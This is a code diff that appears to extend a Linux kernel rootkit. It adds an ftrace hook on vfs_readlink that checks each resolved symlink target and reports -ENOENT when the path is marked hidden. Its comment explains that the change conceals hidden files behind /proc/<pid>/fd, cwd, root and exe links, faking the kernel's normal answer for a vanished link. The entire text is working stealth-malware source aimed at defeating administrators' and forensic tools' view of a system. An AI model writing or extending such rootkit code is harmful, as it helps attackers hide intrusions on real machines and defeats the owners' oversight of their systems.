@@ -23,10 +23,47 @@ static notrace asmlinkage long hook_readlink32(const struct pt_regs *regs) {
     return orig_readlink32(regs);
 }
 
+/* v8.10: readlink(2) resolves the link TARGET after the syscall-path hook
+ * runs, so /proc/<pid>/fd/N, cwd, root and exe — none of which carry a
+ * hidden name — still printed the hidden path they resolve to. Hook
+ * vfs_readlink (the shared resolver for every readlinkat caller) and
+ * post-filter the filled user buffer: if the resolved target is hidden,
+ * report -ENOENT, the same answer the kernel gives for a vanished
+ * /proc/<pid>/fd link. */
+static int (*orig_vfs_readlink)(struct dentry *, char __user *, int);
+
+static notrace long hooked_vfs_readlink(struct dentry *dentry,
+                                        char __user *buffer, int bufsiz)
+{
+    char *buf;
+    long copied;
+    long ret;
+
+    ret = orig_vfs_readlink(dentry, buffer, bufsiz);
+    if (ret <= 0)
+        return ret;
+
+    buf = __getname();
+    if (!buf)
+        return ret; /* fail-open: buffer already filled */
+
+    copied = strncpy_from_user(buf, buffer, PATH_MAX - 1);
+    if (copied >= 0) {
+        buf[PATH_MAX - 1] = '\0';
+        if (should_hide_path_kern(buf)) {
+            __putname(buf);
+            return -ENOENT;
+        }
+    }
+    __putname(buf);
+    return ret;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_readlink", hook_readlink, &orig_readlink),
     HOOK("__ia32_sys_readlink", hook_readlink32, &orig_readlink32),
+    HOOK("vfs_readlink", hooked_vfs_readlink, &orig_vfs_readlink),
 };
 #else
 /* <4.17: bodies are ftrace-style — registered but inert would crash
